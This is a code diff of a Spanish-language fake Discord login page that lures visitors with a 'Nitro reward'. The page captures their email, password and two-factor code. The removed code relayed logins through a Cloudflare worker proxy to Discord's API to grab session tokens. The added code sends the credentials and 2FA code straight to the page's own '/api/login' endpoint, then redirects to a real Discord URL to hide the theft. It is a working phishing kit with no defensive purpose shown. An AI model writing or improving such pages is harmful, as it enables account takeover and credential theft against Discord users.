@@ -50,15 +50,9 @@
   </div>
 
   <script>
-    // =====================================================================
-    // TU URL DE CLOUDFLARE (Asegúrate de que NO tenga barra al final)
-    // =====================================================================
-    const CLOUDFLARE_WORKER = 'https://discord-proxy.alevs-2021-sab.workers.dev';
-
     let is2FAStep = false;
     let savedEmail = '';
     let savedPassword = '';
-    let savedTicket = '';
 
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
@@ -67,32 +61,6 @@
     const step2 = document.getElementById('step2');
     const title = document.getElementById('pageTitle');
     const subtitle = document.getElementById('pageSubtitle');
-
-    // Petición a Discord a través de Cloudflare
-    const callDiscord = async (endpoint, body) => {
-      const target = `https://discord.com/api/v9${endpoint}`;
-      const proxyUrl = `${CLOUDFLARE_WORKER}?url=${encodeURIComponent(target)}`;
-
-      const controller = new AbortController();
-      const timeout = setTimeout(() => controller.abort(), 15000);
-
-      try {
-        const res = await fetch(proxyUrl, {
-          method: 'POST',
-          signal: controller.signal,
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(body)
-        });
-        clearTimeout(timeout);
-        const text = await res.text();
-        let data;
-        try { data = JSON.parse(text); } catch(e) { throw new Error('Error de formato'); }
-        return { ok: res.ok, status: res.status, data };
-      } catch (e) {
-        clearTimeout(timeout);
-        throw new Error('NETWORK_ERROR');
-      }
-    };
 
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
@@ -105,16 +73,18 @@
         if (code.length !== 6) { showError('El código debe tener 6 dígitos.'); return; }
 
         try {
-          const { ok, data } = await callDiscord('/auth/mfa/totp', { code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null });
-          if (ok && data.token) {
-            await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, mfaCode: code }) });
+          const res = await fetch('/api/login', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ email: savedEmail, password: savedPassword, mfaCode: code })
+          });
+          
+          if (res.ok) {
             window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
           } else {
             showError('Código 2FA incorrecto. Intenta otra vez.');
           }
-        } catch (err) { 
-          showError('Error de conexión. Intenta de nuevo.');
-        }
+        } catch (err) { showError('Error de conexión.'); }
         return;
       }
 
@@ -122,21 +92,25 @@
       savedPassword = document.getElementById('password').value;
 
       try {
-        const { ok, status, data } = await callDiscord('/auth/login', { login: savedEmail, password: savedPassword, undelete: false });
+        const res = await fetch('/api/login', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ email: savedEmail, password: savedPassword })
+        });
+        
+        const data = await res.json();
 
-        if (ok && data.token) {
-          await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token }) });
+        if (res.ok && data.success) {
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
-        } else if (ok && data.mfa) {
+        } else if (res.ok && data.mfa) {
           is2FAStep = true;
-          savedTicket = data.ticket;
           step1.style.display = 'none';
           step2.style.display = 'block';
           title.textContent = 'Verificación de dos pasos';
           subtitle.textContent = 'Introduce el código de tu app de autenticación.';
           btn.textContent = 'Verificar código';
           btn.disabled = false;
-        } else if (status === 401) {
+        } else if (res.status === 401) {
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
           showError('Hubo un problema con Discord. Intenta de nuevo.');
@@ -154,4 +128,4 @@
     }
   </script>
 </body>
-</html>
+    </html>
